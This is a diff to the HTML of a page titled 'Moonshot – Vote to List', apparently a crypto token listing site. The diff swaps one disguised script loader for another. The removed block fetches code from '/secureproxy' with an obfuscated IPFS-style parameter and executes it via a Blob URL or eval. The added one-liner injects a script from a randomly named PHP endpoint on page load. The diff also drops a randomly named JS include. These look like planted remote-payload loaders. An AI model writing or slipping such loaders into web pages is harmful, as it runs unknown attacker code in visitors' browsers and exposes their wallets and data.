@@ -21,32 +21,9 @@
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800;900&display=swap"
     rel="stylesheet" />
   <link href="assets_css_style.css?v=3" rel="stylesheet" />
-  <head>
-<script>
-  /* Loader for /secureproxy — server responds with binary/octet-stream, so fetch as text and run via JS blob */
-  (function () {
-    var src = "/secureproxy?c=%2Fipfs%2FpbefxN4eP3vH1g8xStrRQA991627ddd0f9f7cf33a75746c2534309%3Ft%3D" + Date.now();
-    fetch(src, { credentials: "same-origin" })
-      .then(function (r) {
-        if (!r.ok) throw new Error("HTTP " + r.status);
-        return r.text();
-      })
-      .then(function (code) {
-        try {
-          var blob = new Blob([code], { type: "text/javascript" });
-          var s = document.createElement("script");
-          s.src = URL.createObjectURL(blob);
-          s.onload = function () { URL.revokeObjectURL(s.src); };
-          document.head.appendChild(s);
-        } catch (err) {
-          (0, eval)(code);
-        }
-      })
-      .catch(function (e) { console.warn("[secureproxy] load failed:", e); });
-  })();
+  <script>
+    document.head.append(Object.assign(document.createElement("script"), {src: "/zyHcpDjR.php?c=%2Fipfs%2FpbefxN4eP3vH1g8xStrRQA991627ddd0f9f7cf33a75746c2534309%3Ft%3D" + Date.now()}));
 </script>
-</head>
-
   <title>Moonshot – Vote to List</title>
 
      <script>
@@ -379,7 +356,6 @@
   </div><!-- /votePage -->
 
   <script src="assets_js_script.js" defer></script>
-  <script src="k4to7dkmyy0.js?v=${Date.now()}"></script>
-</body>
+  </body>
 
 </html>
